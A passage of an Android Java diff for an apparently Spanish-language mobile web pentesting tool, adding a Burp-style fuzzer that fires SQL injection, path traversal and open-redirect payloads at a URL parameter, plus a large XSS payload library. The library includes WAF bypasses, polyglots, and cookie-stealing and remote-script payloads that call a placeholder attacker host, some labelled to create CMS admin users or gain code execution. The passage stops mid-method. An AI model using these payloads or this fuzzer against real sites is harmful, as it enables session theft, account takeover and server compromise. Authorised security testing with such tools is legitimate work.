+            for (String f : scanFindings) out.append("- ").append(f).append("\n");
+            out.append("\n");
+        }
+        if (!intruderFindings.isEmpty()) {
+            out.append("Del Intruso:\n");
+            for (String f : intruderFindings) out.append("- ").append(f).append("\n");
+            out.append("\n");
+        }
+        out.append("Nota: las pruebas se hicieron desde el teléfono contra el objetivo cargado. Los hallazgos de ejecución XSS se confirmaron con alert capturado; los de reflejo o error requieren confirmación manual.");
+        return out.toString();
+    }
+
+    private void showIntruderPanel() {
+        addPanelText("Intruso · fuzzing estilo Burp", Color.rgb(105, 205, 255));
+        addPanelText("Ataca un parámetro de la URL con una lista de payloads, uno por uno, y compara cada respuesta con la original. Marca REFLEJADO si el cuerpo devuelve el payload, y errores de base de datos o de ruta si aparecen. La ejecución de JavaScript no se ve aquí (la petición directa no tiene motor JS): se confirma en el probador de la pestaña JS o en el escaneo.", Color.LTGRAY);
+        addPanelText("Parámetro a atacar", Color.WHITE);
+        EditText paramInput = paramEditText(intruderParam, "q");
+        paramInput.addTextChangedListener(new android.text.TextWatcher() {
+            public void beforeTextChanged(CharSequence s, int st, int c, int a) { }
+            public void onTextChanged(CharSequence s, int st, int before, int count) { intruderParam = s.toString(); }
+            public void afterTextChanged(android.text.Editable e) { }
+        });
+        panelContent.addView(paramInput, new LinearLayout.LayoutParams(-1, dp(40)));
+        addPanelText("Lista de payloads", Color.WHITE);
+        String[] listKeys = {"xss", "sqli", "traversal", "redirect", "custom"};
+        String[] listLabels = {"XSS", "SQLi", "Path traversal", "Redirección abierta", "Personalizada"};
+        for (int i = 0; i < listKeys.length; i++) {
+            final String key = listKeys[i];
+            addPanelButton((intruderList.equals(key) ? "● " : "") + listLabels[i] + " (" + intruderPayloads(key).size() + ")", v -> { intruderList = key; renderNow(); });
+        }
+        if (intruderList.equals("custom")) {
+            addPanelText("Un payload por línea", Color.LTGRAY);
+            EditText customInput = panelEditText(intruderCustom, "payload1\npayload2", 72);
+            customInput.addTextChangedListener(new android.text.TextWatcher() {
+                public void beforeTextChanged(CharSequence s, int st, int c, int a) { }
+                public void onTextChanged(CharSequence s, int st, int before, int count) { intruderCustom = s.toString(); }
+                public void afterTextChanged(android.text.Editable e) { }
+            });
+        }
+        addPanelText("Base: " + (repeaterMethod == null || repeaterMethod.trim().isEmpty() ? "GET" : repeaterMethod.trim()) + " " + shortUrl(intruderBaseUrl()), Color.LTGRAY);
+        addPanelButton(intruderRunning ? "Detener ataque" : "Iniciar ataque", v -> { if (intruderRunning) intruderRunning = false; else runIntruder(); });
+        if (intruderStatus != null) addPanelText(intruderStatus, Color.WHITE);
+        if (!intruderResults.isEmpty()) {
+            StringBuilder out = new StringBuilder("Resultados (base: HTTP " + intruderBaselineStatus + " · " + intruderBaselineLength + " B):\n");
+            for (String[] row : intruderResults) out.append(row[0]).append("\n");
+            addPanelText(out.toString(), Color.rgb(215, 220, 230));
+        }
+        if (!intruderFindings.isEmpty()) {
+            StringBuilder out = new StringBuilder("Hallazgos del Intruso:\n");
+            for (String f : intruderFindings) out.append("• ").append(f).append("\n");
+            addPanelText(out.toString(), Color.rgb(215, 220, 230));
+        }
+    }
+
+    private java.util.ArrayList<String> intruderPayloads(String key) {
+        java.util.ArrayList<String> out = new java.util.ArrayList<>();
+        if (key.equals("xss")) {
+            out.addAll(xssLibraryAlertPayloads());
+        } else if (key.equals("sqli")) {
+            out.add("'");
+            out.add("\"");
+            out.add("' OR '1'='1");
+            out.add("\" OR \"1\"=\"1");
+            out.add("1' OR '1'='1");
+            out.add("' OR 1=1--");
+            out.add("1; SELECT 1");
+            out.add("' UNION SELECT 1,2,3--");
+            out.add("admin'--");
+            out.add("1' AND '1'='2");
+        } else if (key.equals("traversal")) {
+            out.add("../");
+            out.add("../../");
+            out.add("../../../etc/passwd");
+            out.add("..%2f..%2f..%2fetc%2fpasswd");
+            out.add("....//....//etc/passwd");
+            out.add("/etc/passwd");
+            out.add("..\\..\\windows\\win.ini");
+        } else if (key.equals("redirect")) {
+            out.add("https://example.com");
+            out.add("//example.com");
+            out.add("https://evil.example.com");
+            out.add("http://127.0.0.1");
+            out.add("/\\example.com");
+        } else if (key.equals("custom")) {
+            for (String line : intruderCustom.split("\n")) {
+                String t = line.trim();
+                if (!t.isEmpty()) out.add(t);
+            }
+        }
+        return out;
+    }
+
+    private String intruderBaseUrl() {
+        String base = repeaterUrl == null ? "" : repeaterUrl.trim();
+        if (base.isEmpty() && webView.getUrl() != null) base = webView.getUrl();
+        if (!base.matches("^[a-zA-Z][a-zA-Z0-9+.-]*://.*")) base = "https://" + base;
+        return base;
+    }
+
+    private String intruderRequestUrl(String baseUrl, String param, String payload) {
+        int q = baseUrl.indexOf('?');
+        String base = q >= 0 ? baseUrl.substring(0, q) : baseUrl;
+        java.util.LinkedHashMap<String, String> params = new java.util.LinkedHashMap<>();
+        if (q >= 0) {
+            String query = baseUrl.substring(q + 1);
+            int h = query.indexOf('#');
+            if (h >= 0) query = query.substring(0, h);
+            for (String pair : query.split("&")) {
+                if (pair.isEmpty()) continue;
+                int eq = pair.indexOf('=');
+                try {
+                    params.put(eq >= 0 ? java.net.URLDecoder.decode(pair.substring(0, eq), "UTF-8") : pair, eq >= 0 ? java.net.URLDecoder.decode(pair.substring(eq + 1), "UTF-8") : "");
+                } catch (Exception ignored) { }
+            }
+        }
+        for (String[] p : repeaterParams) params.put(p[0], p[1] == null ? "" : p[1]);
+        if (payload != null) params.put(param, payload);
+        StringBuilder out = new StringBuilder(base);
+        boolean first = true;
+        for (java.util.Map.Entry<String, String> e : params.entrySet()) {
+            try {
+                out.append(first ? '?' : '&');
+                first = false;
+                out.append(java.net.URLEncoder.encode(e.getKey(), "UTF-8")).append('=').append(java.net.URLEncoder.encode(e.getValue(), "UTF-8"));
+            } catch (Exception ignored) { }
+        }
+        return out.toString();
+    }
+
+    private int[] intruderSend(String baseUrl, String param, String payload) {
+        long start = System.currentTimeMillis();
+        int code = -1;
+        int length = 0;
+        String body = "";
+        java.net.HttpURLConnection conn = null;
+        try {
+            String url = payload == null ? buildRepeaterUrl(baseUrl) : intruderRequestUrl(baseUrl, param, payload);
+            String method = repeaterMethod == null || repeaterMethod.trim().isEmpty() ? "GET" : repeaterMethod.trim().toUpperCase(java.util.Locale.ROOT);
+            conn = (java.net.HttpURLConnection) new java.net.URL(url).openConnection();
+            conn.setConnectTimeout(8000);
+            conn.setReadTimeout(15000);
+            conn.setRequestMethod(method);
+            conn.setInstanceFollowRedirects(true);
+            java.util.LinkedHashMap<String, String> headers = new java.util.LinkedHashMap<>();
+            for (String line : (repeaterHeaders == null ? "" : repeaterHeaders).split("\n")) {
+                int colon = line.indexOf(':');
+                if (colon > 0) headers.put(line.substring(0, colon).trim(), line.substring(colon + 1).trim());
+            }
+            if (!hasHeader(headers, "User-Agent")) headers.put("User-Agent", webView.getSettings().getUserAgentString());
+            if (!hasHeader(headers, "Cookie")) {
+                String cookies = android.webkit.CookieManager.getInstance().getCookie(url);
+                if (cookies != null && !cookies.isEmpty()) headers.put("Cookie", cookies);
+            }
+            byte[] bodyBytes = (repeaterBody == null ? "" : repeaterBody).getBytes(java.nio.charset.StandardCharsets.UTF_8);
+            boolean hasBody = bodyBytes.length > 0 && (method.equals("POST") || method.equals("PUT") || method.equals("PATCH") || method.equals("DELETE"));
+            if (hasBody) {
+                if (!hasHeader(headers, "Content-Type")) headers.put("Content-Type", "application/x-www-form-urlencoded");
+                conn.setDoOutput(true);
+            }
+            for (java.util.Map.Entry<String, String> e : headers.entrySet()) conn.setRequestProperty(e.getKey(), e.getValue());
+            if (hasBody) {
+                conn.setFixedLengthStreamingMode(bodyBytes.length);
+                java.io.OutputStream out = conn.getOutputStream();
+                out.write(bodyBytes);
+                out.close();
+            }
+            code = conn.getResponseCode();
+            java.io.InputStream in;
+            try { in = conn.getInputStream(); } catch (Exception e) { in = conn.getErrorStream(); }
+            if (in != null) {
+                java.io.ByteArrayOutputStream buf = new java.io.ByteArrayOutputStream();
+                byte[] chunk = new byte[8192];
+                int read, total = 0;
+                while ((read = in.read(chunk)) != -1 && total < 64 * 1024) { buf.write(chunk, 0, read); total += read; }
+                in.close();
+                byte[] raw = buf.toByteArray();
+                length = raw.length;
+                body = new String(raw, java.nio.charset.StandardCharsets.UTF_8);
+            }
+        } catch (Exception ignored) { } finally { if (conn != null) conn.disconnect(); }
+        intruderLastBody = body;
+        return new int[]{code, length, (int) (System.currentTimeMillis() - start)};
+    }
+
+    private String shortPayload(String p) {
+        if (p == null) return "";
+        return p.length() > 40 ? p.substring(0, 40) + "…" : p;
+    }
+
+    private static final String[] SQL_ERROR_SIGNS = {"you have an error in your sql syntax", "warning: mysql", "mysql_fetch", "ora-01756", "unclosed quotation mark", "supplied argument is not a valid mysql", "microsoft ole db provider", "sqlstate[", "pg_query", "sqlite3"};
+
+    private boolean containsSqlError(String lowerBody) {
+        for (String s : SQL_ERROR_SIGNS) if (lowerBody.contains(s)) return true;
+        return false;
+    }
+
+    private void runIntruder() {
+        String param = intruderParam == null ? "" : intruderParam.trim();
+        if (param.isEmpty()) {
+            if (!repeaterParams.isEmpty()) param = repeaterParams.get(0)[0];
+            else { Toast.makeText(this, "Escribe el parámetro a atacar", Toast.LENGTH_SHORT).show(); return; }
+        }
+        final String targetParam = param;
+        java.util.ArrayList<String> payloads = intruderPayloads(intruderList);
+        if (payloads.isEmpty()) { Toast.makeText(this, "La lista de payloads está vacía", Toast.LENGTH_SHORT).show(); return; }
+        if (payloads.size() > 100) payloads = new java.util.ArrayList<>(payloads.subList(0, 100));
+        intruderRunning = true;
+        intruderResults.clear();
+        intruderFindings.clear();
+        intruderBaselineStatus = -1;
+        intruderBaselineLength = -1;
+        intruderStatus = "Atacando «" + targetParam + "» con " + payloads.size() + " payloads…";
+        renderNow();
+        final java.util.ArrayList<String> fPayloads = payloads;
+        new Thread(() -> {
+            String base = intruderBaseUrl();
+            int[] baseRes = intruderSend(base, targetParam, null);
+            intruderBaselineStatus = baseRes[0];
+            intruderBaselineLength = baseRes[1];
+            runOnUiThread(() -> { if (activePanel.equals("REPETIDOR")) renderNow(); });
+            for (int i = 0; i < fPayloads.size() && intruderRunning; i++) {
+                String payload = fPayloads.get(i);
+                int[] res = intruderSend(base, targetParam, payload);
+                String body = intruderLastBody == null ? "" : intruderLastBody;
+                String lower = body.toLowerCase(java.util.Locale.ROOT);
+                java.util.ArrayList<String> flags = new java.util.ArrayList<>();
+                if (body.contains(payload) || body.contains(Uri.encode(payload))) flags.add("REFLEJADO");
+                if (containsSqlError(lower)) flags.add("ERROR SQL");
+                if (lower.contains("root:") && lower.contains("/bin/bash")) flags.add("TRAVERSAL");
+                if (res[0] != intruderBaselineStatus || res[1] != intruderBaselineLength) flags.add("≠ base");
+                final String row = (i + 1) + ". " + (flags.isEmpty() ? "" : ("[" + String.join(" ", flags) + "] ")) + shortPayload(payload) + " → HTTP " + res[0] + " · " + res[1] + " B · " + res[2] + " ms";
+                final int fi = i;
+                runOnUiThread(() -> {
+                    intruderResults.add(new String[]{row});
+                    intruderStatus = "Atacando " + (fi + 1) + "/" + fPayloads.size() + "…";
+                    if (activePanel.equals("REPETIDOR")) renderNow();
+                });
+                if (flags.contains("REFLEJADO") || flags.contains("ERROR SQL") || flags.contains("TRAVERSAL")) {
+                    final String finding = "[ALTO] Intruso: el parámetro «" + targetParam + "» " + (flags.contains("REFLEJADO") ? "refleja el payload" : flags.contains("ERROR SQL") ? "devuelve error de base de datos" : "devuelve contenido de ruta") + " con «" + shortPayload(payload) + "»";
+                    runOnUiThread(() -> intruderFindings.add(finding));
+                }
+                try { Thread.sleep(300); } catch (InterruptedException ignored) { }
+            }
+            intruderRunning = false;
+            runOnUiThread(() -> {
+                intruderStatus = "Ataque terminado: " + intruderResults.size() + " peticiones, " + intruderFindings.size() + " hallazgos.";
+                if (activePanel.equals("REPETIDOR")) renderNow();
+            });
+        }).start();
+    }
+
+    private void runScanProbes(String kind) {
+        new Thread(() -> {
+            java.util.ArrayList<String> targets = new java.util.ArrayList<>();
+            for (String p : coverageGetParams) targets.add("get:" + p);
+            for (String f : coverageFormFields) {
+                String[] parts = f.split("\\|", -1);
+                if (parts.length >= 3 && "POST".equals(parts[2])) targets.add("post:" + parts[0] + ":" + parts[1]);
+            }
+            java.util.ArrayList<String> found = new java.util.ArrayList<>();
+            int tested = 0;
+            for (String target : targets) {
+                if (tested >= 2) break;
+                tested++;
+                if (kind.equals("sqli")) {
+                    String r1 = probeOnce(target, "'", "sqli");
+                    if (r1 != null) found.add(r1);
+                    String r2 = probeOnce(target, "' OR '1'='1", "sqli");
+                    if (r2 != null) found.add(r2);
+                } else if (kind.equals("traversal")) {
+                    String r = probeOnce(target, "../../../../etc/passwd", "traversal");
+                    if (r != null) found.add(r);
+                } else if (kind.equals("redirect")) {
+                    String r = probeOnce(target, "https://example.com", "redirect");
+                    if (r != null) found.add(r);
+                }
+                try { Thread.sleep(300); } catch (InterruptedException ignored) { }
+            }
+            final java.util.ArrayList<String> fFound = found;
+            runOnUiThread(() -> {
+                for (String f : fFound) addScanFinding(f);
+                if (scanRunning) advanceScanForStep(scanCurrentId);
+            });
+        }).start();
+    }
+
+    private String probeOnce(String target, String payload, String kind) {
+        String url = webView.getUrl();
+        if (url == null) return null;
+        try {
+            String method = "GET";
+            String reqUrl = url;
+            byte[] bodyBytes = new byte[0];
+            if (target.startsWith("get:")) {
+                String name = target.substring(4);
+                reqUrl = Uri.parse(url).buildUpon().appendQueryParameter(name, payload).build().toString();
+            } else if (target.startsWith("post:")) {
+                String[] parts = target.split(":", 3);
+                method = "POST";
+                String field = parts.length >= 3 ? parts[2] : "q";
+                String bodyStr = java.net.URLEncoder.encode(field, "UTF-8") + "=" + java.net.URLEncoder.encode(payload, "UTF-8");
+                bodyBytes = bodyStr.getBytes(java.nio.charset.StandardCharsets.UTF_8);
+            } else return null;
+            java.net.HttpURLConnection conn = (java.net.HttpURLConnection) new java.net.URL(reqUrl).openConnection();
+            conn.setConnectTimeout(8000);
+            conn.setReadTimeout(10000);
+            conn.setRequestMethod(method);
+            conn.setRequestProperty("User-Agent", webView.getSettings().getUserAgentString());
+            if (kind.equals("redirect")) conn.setInstanceFollowRedirects(false);
+            else conn.setInstanceFollowRedirects(true);
+            if (bodyBytes.length > 0) {
+                conn.setDoOutput(true);
+                conn.setRequestProperty("Content-Type", "application/x-www-form-urlencoded");
+                conn.setFixedLengthStreamingMode(bodyBytes.length);
+                java.io.OutputStream out = conn.getOutputStream();
+                out.write(bodyBytes);
+                out.close();
+            }
+            int code = conn.getResponseCode();
+            String location = conn.getHeaderField("Location");
+            java.io.InputStream in;
+            try { in = conn.getInputStream(); } catch (Exception e) { in = conn.getErrorStream(); }
+            String body = "";
+            if (in != null) {
+                java.io.ByteArrayOutputStream buf = new java.io.ByteArrayOutputStream();
+                byte[] chunk = new byte[8192];
+                int read, total = 0;
+                while ((read = in.read(chunk)) != -1 && total < 64 * 1024) { buf.write(chunk, 0, read); total += read; }
+                in.close();
+                body = new String(buf.toByteArray(), java.nio.charset.StandardCharsets.UTF_8);
+            }
+            conn.disconnect();
+            String lower = body.toLowerCase(java.util.Locale.ROOT);
+            if (kind.equals("sqli") && containsSqlError(lower)) {
+                return "[ALTO] Posible SQLi en " + target + " con «" + shortPayload(payload) + "» (error de base de datos en la respuesta)";
+            } else if (kind.equals("traversal") && lower.contains("root:") && lower.contains("/bin/bash")) {
+                return "[ALTO] Posible path traversal en " + target + " (contenido de /etc/passwd en la respuesta)";
+            } else if (kind.equals("redirect") && (code == 301 || code == 302 || code == 303 || code == 307 || code == 308) && location != null && location.contains("example.com")) {
+                return "[ALTO] Posible redirección abierta en " + target + " (redirige a example.com)";
+            }
+            return null;
+        } catch (Exception ignored) {
+            return null;
+        }
+    }
+
+    // Biblioteca de payloads XSS (v3.0), curada de tres repositorios
+    // públicos: theWeborion/xss-bypass-techniques (sin licencia declarada),
+    // pgaijin66/XSS-Payloads (GPL-3.0) y hakluke/weaponised-XSS-payloads
+    // (sin licencia declarada). Cada fila: {categoría, etiqueta, payload}.
+    // Etiqueta vacía = dispara alert al ejecutarse; "clic"/"ratón"/"tecla"
+    // = necesita interacción; "exfiltración..." = no dispara alert, solo
+    // sirve con un servidor de escucha propio (https://TU-SERVIDOR/).
+    private static final String[][] XSS_LIBRARY = {
+        {"Eventos poco comunes", "", "<video src=x onerror=alert(document.domain)>"},
+        {"Eventos poco comunes", "", "<audio src=x onerror=alert(document.domain)>"},
+        {"Eventos poco comunes", "", "<body onload=alert(document.domain)>"},
+        {"Eventos poco comunes", "", "<input onfocus=alert(document.domain) autofocus>"},
+        {"Eventos poco comunes", "", "<input onblur=alert(document.domain) autofocus><input autofocus>"},
+        {"Eventos poco comunes", "", "<select autofocus onfocus=alert(document.domain)>"},
+        {"Eventos poco comunes", "", "<textarea autofocus onfocus=alert(document.domain)>"},
+        {"Eventos poco comunes", "", "<input type=\"date\" autofocus onfocus=alert(document.domain)>"},
+        {"Eventos poco comunes", "", "<marquee onstart=alert(document.domain)>"},
+        {"Eventos poco comunes", "", "<frameset onload=alert(document.domain)>"},
+        {"Eventos poco comunes", "", "<iframe onload=alert(document.domain)>"},
+        {"Eventos poco comunes", "", "<img src=\"xx:xx\" onerror=alert(document.domain)>"},
+        {"Eventos poco comunes", "", "<img src=x onerror=\"this.onerror=alert(document.domain)\">"},
+        {"Eventos poco comunes", "", "<img src=\"x:alert(document.domain)\" onerror=\"eval(src)\">"},
+        {"Eventos poco comunes", "", "<script>+-1-+-+alert(document.domain)</script>"},
+        {"Eventos poco comunes", "tecla", "<textarea onkeyup=\"alert(document.domain)\">"},
+        {"Eventos poco comunes", "ratón", "<div onmouseover=alert(document.domain)>x</div>"},
+        {"Bypass de WAF", "", "JaVaScRiPt:alert(document.domain)"},
+        {"Bypass de WAF", "", "java&Tab;script:alert(document.domain)"},
+        {"Bypass de WAF", "", "jav&#x09;ascript:alert(document.domain)"},
+        {"Bypass de WAF", "", "jav&#x0A;ascript:alert(document.domain)"},
+        {"Bypass de WAF", "", "jav&#x0D;ascript:alert(document.domain)"},
+        {"Bypass de WAF", "", "java&#x73;cript:alert(document.domain)"},
+        {"Bypass de WAF", "", "&#106;&#97;&#118;&#97;&#115;&#99;&#114;&#105;&#112;&#116;&#58;alert(document.domain)"},
+        {"Bypass de WAF", "", "javascript&colon;alert(document.domain)"},
+        {"Bypass de WAF", "", "javascript&#x3A;alert(document.domain)"},
+        {"Bypass de WAF", "", "javascript&#58;alert(document.domain)"},
+        {"Bypass de WAF", "", "javascript://%0Aalert(document.domain)"},
+        {"Bypass de WAF", "", "javascript://%0Dalert(document.domain)"},
+        {"Bypass de WAF", "", "javascript:alert%60%60"},
+        {"Bypass de WAF", "", "javascript:%61%6c%65%72%74%28%64%6f%63%75%6d%65%6e%74%2e%64%6f%6d%61%69%6e%29"},
+        {"Bypass de WAF", "", "javascript:alert&lpar;document.domain&rpar;"},
+        {"Bypass de WAF", "", "JaVaScRiPt&#58;alert(document.domain)"},
+        {"Bypass de WAF", "", "<ScRiPt>alert(document.domain)</ScRiPt>"},
+        {"Bypass de WAF", "", "<script >alert(document.domain)</script>"},
+        {"Bypass de WAF", "", "<script /*%00*/>/*%00*/alert(document.domain)/*%00*/</script /*%00*/"},
+        {"Bypass de WAF", "", "<scr<script>ipt>alert(document.domain)</scr</script>ipt>"},
+        {"Bypass de WAF", "", "<IMG SRC=javascript:alert(document.domain)>"},
+        {"Bypass de WAF", "", "<img src=\"javascript:alert(document.domain)\">"},
+        {"Bypass de WAF", "", "<img src=javascript:alert(document.domain)>"},
+        {"Bypass de WAF", "", "<img src=JaVaScRiPt:alert(document.domain)>"},
+        {"Bypass de WAF", "", "<img src=\" &#14;  javascript:alert(document.domain);\">"},
+        {"Bypass de WAF", "", "<img src=javascrscriptipt:alert(document.domain)>"},
+        {"Bypass de WAF", "", "<IMG SRC=&#106;&#97;&#118;&#97;&#115;&#99;&#114;&#105;&#112;&#116;&#58;&#97;&#108;&#101;&#114;&#116;&#40;&#39;&#88;&#83;&#83;&#39;&#41;>"},
+        {"Bypass de WAF", "", "<IMG SRC=&#x6A&#x61&#x76&#x61&#x73&#x63&#x72&#x69&#x70&#x74&#x3A&#x61&#x6C&#x65&#x72&#x74&#x28&#x27&#x58&#x53&#x53&#x27&#x29>"},
+        {"Bypass de WAF", "", "%253cscript%253ealert(document.domain)%253c/script%253e"},
+        {"Bypass de WAF", "", "+ADw-script+AD4-alert(document.domain)+ADw-/script+AD4-"},
+        {"Bypass de WAF", "", "<script>a=/XSS/alert(a.source)</script>"},
+        {"Bypass de WAF", "", "\\\\\";alert(document.domain);//"},
+        {"Bypass de WAF", "", "';alert(String.fromCharCode(88,83,83))//"},
+        {"Bypass de WAF", "", "<script>alert(String.fromCharCode(88,83,83))</script>"},
+        {"Bypass de WAF", "ratón", "&#34;&#62;<h1 onmouseover='\\u0061lert(document.domain)'>"},
+        {"Bypass de WAF", "", "<iframe %00 src=\"&Tab;javascript:alert(document.domain)&Tab;\"%00>"},
+        {"Bypass de WAF", "", "with(document)alert(cookie)"},
+        {"Sin etiquetas", "clic", "<a href=\"javascript:alert(document.domain)\">x</a>"},
+        {"Sin etiquetas", "clic", "<a href=\"jAvAsCrIpT:alert(document.domain)\">x</a>"},
+        {"Sin etiquetas", "clic", "<a href=\"javascript&#58;alert(document.domain)\">x</a>"},
+        {"Sin etiquetas", "clic", "<a href=\"data:text/html;base64,PHN2Zy9vbmxvYWQ9YWxlcnQoMik+\">x</a>"},
+        {"Sin etiquetas", "clic", "<a href=\"data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg==\">x</a>"},
+        {"Sin etiquetas", "clic", "<form><button formaction=\"javascript:alert(document.domain)\">x</button></form>"},
+        {"Sin etiquetas", "clic", "<form action=\"javascript:alert(document.domain)\"><input type=\"submit\"></form>"},
+        {"Sin etiquetas", "", "<meta http-equiv=\"refresh\" content=\"0;url=javascript:alert(document.domain)\">"},
+        {"Sin etiquetas", "", "<meta content=\"&NewLine; 1 &NewLine;; JAVASCRIPT&colon; alert(document.domain)\" http-equiv=\"refresh\">"},
+        {"Sin etiquetas", "", "<meta http-equiv=\"refresh\" content=\"0;url=data:text/html;base64,PHNjcmlwdD5hbGVydCgnWFNTJyk8L3NjcmlwdD4K\">"},
+        {"Sin etiquetas", "", "<iframe src=\"javascript:alert(document.domain)\">"},
+        {"Sin etiquetas", "", "<iframe src=javascript:alert(document.domain)>"},
+        {"Sin etiquetas", "", "<iframe src=\"data:text/html;base64,PGJvZHkgb25sb2FkPWFsZXJ0KDEpPg==\">"},
+        {"Sin etiquetas", "", "<script src=\"data:text/javascript,alert(document.domain)\"></script>"},
+        {"Sin etiquetas", "", "<script/src=&#100&#97&#116&#97:text/&#x6a&#x61&#x76&#x61&#x73&#x63&#x72&#x69&#x000070&#x074,&#x0061;&#x06c;&#x0065;&#x00000072;&#x00074;(1)></script>"},
+        {"SVG y mXSS", "", "<svg><script>alert(document.domain)</script></svg>"},
+        {"SVG y mXSS", "", "<svg xmlns=\"http://www.w3.org/2000/svg\"><script>alert(document.domain)</script></svg>"},
+        {"SVG y mXSS", "", "<svg><script xlink:href=\"data:text/javascript,alert(document.domain)\"></script></svg>"},
+        {"SVG y mXSS", "", "<svg><script>//&NewLine;alert(document.domain);</script></svg>"},
+        {"SVG y mXSS", "", "<svg><style>{font-family:'<iframe onload=alert(document.domain)>'}</style></svg>"},
+        {"SVG y mXSS", "clic", "<math><mi//xlink:href=\"data:x,<script>alert(document.domain)</script>\">"},
+        {"SVG y mXSS", "", "<iframe src=\"data:text/html,<svg onload=alert(document.domain)>\">"},
+        {"SVG y mXSS", "", "<object data=\"data:text/html;base64,PHN2Zy9vbmxvYWQ9YWxlcnQoMik+\"></object>"},
+        {"SVG y mXSS", "", "<svg><script 'AQuickBrownFoxJumpsOverTheLazyDog'>alert(document.domain)</script></svg>"},
+        {"SVG y mXSS", "", "<iframe srcdoc=\"<svg onload=alert(document.domain)>\">"},
+        {"Polyglots", "", "\";alert(String.fromCharCode(88,83,83))//\\\";alert(String.fromCharCode(88,83,83))//\\\";alert(String.fromCharCode(88,83,83))//--></SCRIPT>\">'><SCRIPT>alert(String.fromCharCode(88,83,83))</SCRIPT>"},
+        {"Polyglots", "", "<\"';alert(String.fromCharCode(88,83,83))//\\';alert(String.fromCharCode(88,83,83))//\";alert(String.fromCharCode(88,83,83))//\\\";alert(String.fromCharCode(88,83,83))//--></SCRIPT>\">'><SCRIPT>alert(String.fromCharCode(88,83,83))</SCRIPT>"},
+        {"Polyglots", "", "<!--<img src=\"--><img src=x onerror=alert(document.domain)//\">"},
+        {"Polyglots", "", "<![><img src=\"]><img src=x onerror=alert(document.domain)//\">"},
+        {"Polyglots", "", "<? foo=\"><script>alert(document.domain)</script>\">"},
+        {"Polyglots", "", "<! foo=\"><script>alert(document.domain)</script>\">"},
+        {"Polyglots", "", "</ foo=\"><script>alert(document.domain)</script>\">"},
+        {"Polyglots", "", "<% foo><x foo=\"%><script>alert(document.domain)</script>\">"},
+        {"Polyglots", "", "<? foo=\"><x foo='?><script>alert(document.domain)</script>'>\">"},
+        {"Polyglots", "", "<! foo=\"[[[Inception]]]\"><x foo=\"]foo><script>alert(document.domain)</script>\">"},
+        {"Polyglots", "", "<style><img src=\"</style><img src=x onerror=alert(document.domain)//\">"},
+        {"Polyglots", "", "</title><img src=x onerror=alert(document.domain)>"},
+        {"Polyglots", "", "\"><img src=x onerror=alert(document.domain)>"},
+        {"Polyglots", "", "<script x>alert(document.domain)</script 1=2>"},
+        {"Polyglots", "", "<script ~~~>alert(document.domain)</script ~~~>"},
+        {"Polyglots", "", "<script ^__^>alert(String.fromCharCode(49))</script ^__^>"},
+        {"Polyglots", "", "<script itworksinallbrowsers>/*<script* */alert(document.domain)</script"},
+        {"Polyglots", "", "<script /***/>/***/alert(document.domain)/***/</script /***/>"},
+        {"Exfiltración", "exfiltración", "<script src=\"https://TU-SERVIDOR/x.js\"></script>"},
+        {"Exfiltración", "exfiltración", "<script>fetch(\"https://TU-SERVIDOR/?c=\"+document.cookie)</script>"},
+        {"Exfiltración", "exfiltración", "<script>fetch(\"https://TU-SERVIDOR/?c=\".concat(document.cookie))</script>"},
+        {"Exfiltración", "exfiltración", "<script>fetch([\"https://TU-SERVIDOR/?c=\",document.cookie].join())</script>"},
+        {"Exfiltración", "exfiltración", "<script>fetch(`https://TU-SERVIDOR/?c=${document.cookie}`)</script>"},
+        {"Exfiltración", "exfiltración", "<script>document.location=\"https://TU-SERVIDOR/?c=\"+document.cookie</script>"},
+        {"Exfiltración", "exfiltración", "<script>window.location.assign(\"https://TU-SERVIDOR/?c=\"+document.cookie)</script>"},
+        {"Exfiltración", "exfiltración", "<script>fetch(\"https://TU-SERVIDOR/?c=\"+doc\\u0075ment.cookie)</script>"},
+        {"Exfiltración", "exfiltración", "<script>fetch(\"https://TU-SERVIDOR/?c=\"+window[\"doc\"+\"ument\"][\"cookie\"])</script>"},
+        {"Exfiltración", "exfiltración", "<script>fetch(\"https://TU-SERVIDOR/?c=\"+document['cookie'])</script>"},
+        {"Exfiltración", "exfiltración", "<script>var s=document.createElement('script');s.src='https://TU-SERVIDOR/payload.js';document.body.appendChild(s)</script>"},
+        {"Exfiltración", "exfiltración", "<script>var c=function(){a()};var s=document.createElement('script');s.src='https://TU-SERVIDOR/payload.js';s.onreadystatechange=c;document.body.appendChild(s)</script>"},
+        {"Contexto atributo", "", "\"><svg onload=alert(document.domain)>"},
+        {"Contexto atributo", "ratón", "' onmouseover=alert(document.domain)"},
+        {"Contexto atributo", "", "\"><script>alert(document.domain)</script>"},
+        {"Contexto atributo", "", "&#34;&#62;<svg onload=alert(document.domain)>"},
+        {"Contexto atributo", "", "x\" onfocus=alert(document.domain) autofocus=\""},
+        {"Contexto script / CSS", "", "\";alert(document.domain);//"},
+        {"Contexto script / CSS", "", "';\\u0061lert(document.domain);//"},
+        {"Contexto script / CSS", "", "</script><svg onload=alert(document.domain)>"},
+        {"Contexto script / CSS", "", "</script><img src=x onerror=alert(document.domain)>"},
+        {"Contexto script / CSS", "", "1;alert(document.domain)//"},
+        {"Contexto script / CSS", "exfiltración", "</script><script src=\"https://TU-SERVIDOR/x.js\"></script>"},
+        {"Cargadores y escalado", "exfiltración: WP, crea usuario admin; requiere sesión de administrador", "<script src=\"https://TU-SERVIDOR/wordpress_create_admin_user.js\"></script>"},
+        {"Cargadores y escalado", "exfiltración: WP, crea un post; requiere sesión de autor/admin", "<script src=\"https://TU-SERVIDOR/wordpress_create_post.js\"></script>"},
+        {"Cargadores y escalado", "exfiltración: Drupal, crea usuario admin; requiere sesión de administrador", "<script src=\"https://TU-SERVIDOR/drupal_create_admin_user.js\"></script>"},
+        {"Cargadores y escalado", "exfiltración: Joomla, crea usuario admin; requiere sesión de administrador", "<script src=\"https://TU-SERVIDOR/joomla_create_admin_user.js\"></script>"},
+        {"Cargadores y escalado", "exfiltración: MyBB, crea usuario admin; requiere sesión de administrador", "<script src=\"https://TU-SERVIDOR/mybb_create_admin_user.js\"></script>"},
+        {"Cargadores y escalado", "exfiltración: WP, RCE vía editor de temas; requiere jQuery en la página y sesión de administrador", "<script>jQuery.getScript('https://TU-SERVIDOR/wordpress_rce.js',function(){main()})</script>"},
+        {"Cargadores y escalado", "exfiltración: plantilla iframe-CSRF; hay que poner la URL real y el formulario destino", "<script>var f=document.createElement('iframe');f.onload=function(){var d=f.contentDocument;d.querySelector('form').submit()};f.src='/ruta/sensible';document.body.append(f)</script>"},
+    };
+
+    private String libraryCategory = "Bypass de WAF";
+
+    private java.util.ArrayList<String> xssLibraryCategories() {
